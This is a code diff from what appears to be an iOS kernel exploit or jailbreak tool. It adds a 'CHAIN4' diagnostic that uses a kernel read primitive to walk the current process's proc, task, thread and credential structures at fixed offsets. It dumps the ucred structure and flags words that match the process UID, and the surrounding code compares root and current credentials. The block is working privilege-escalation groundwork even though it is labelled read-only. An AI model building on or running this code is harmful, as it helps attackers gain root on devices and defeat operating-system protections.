@@ -1693,6 +1693,44 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         rootCredential, haveRoot, credential,
         (haveRoot && rootCredential > credential) ? 1 : 0]];
 
+    // --- CHAIN4 diagnostic (read-only, no writes) ---
+    uint64_t c4c = 0, c4t = 0, c4p = 0, c4thread = 0, c4tro = 0, c4cred = 0;
+    BOOL c4ok = [self chainResolveFull:getpid() c:&c4c t:&c4t p:&c4p
+                                thread:&c4thread tro:&c4tro
+                            credential:&c4cred];
+    [self append:[NSString stringWithFormat:
+        @"CHAIN4_DRYRUN pid=%d ok=%d proc=%#llx task=%#llx thread=%#llx "
+        @"tro=%#llx credential=%#llx",
+        getpid(), c4ok, c4p, c4t, c4thread, c4tro, c4cred]];
+    if (c4p) {
+        uint64_t procRo4 = 0, procCred4 = 0;
+        krw_kreadbuf(c4p + 0x18, &procRo4, sizeof(procRo4));
+        if ([self chainLooksLikeKernelPointer:procRo4]) {
+            krw_kreadbuf(procRo4 + 0x30, &procCred4, sizeof(procCred4));
+        }
+        uint64_t target4 = [self chainLooksLikeKernelPointer:c4cred]
+            ? c4cred : procCred4;
+        [self append:[NSString stringWithFormat:
+            @"CHAIN4_DRYRUN proc_ro=%#llx proc_cred=%#llx target=%#llx",
+            procRo4, procCred4, target4]];
+        if ([self chainLooksLikeKernelPointer:target4]) {
+            uint8_t w4[0x60];
+            memset(w4, 0, sizeof(w4));
+            int wst = krw_kreadbuf(target4, w4, sizeof(w4));
+            [self append:[NSString stringWithFormat:
+                @"CHAIN4_DRYRUN ucred read status=%d", wst]];
+            uint32_t uid4 = currentUID;
+            for (unsigned off = 0; off + 8 <= sizeof(w4); off += 8) {
+                uint64_t word = 0;
+                memcpy(&word, w4 + off, 8);
+                uint32_t low4 = (uint32_t)(word & 0xffffffffULL);
+                [self append:[NSString stringWithFormat:
+                    @"CHAIN4_DRYRUN ucred+%#x = %#llx%@", off, word,
+                    low4 == uid4 ? @" <-- UID MATCH" : @""]];
+            }
+        }
+    }
+
     return KRWStatusOK;
 }
 
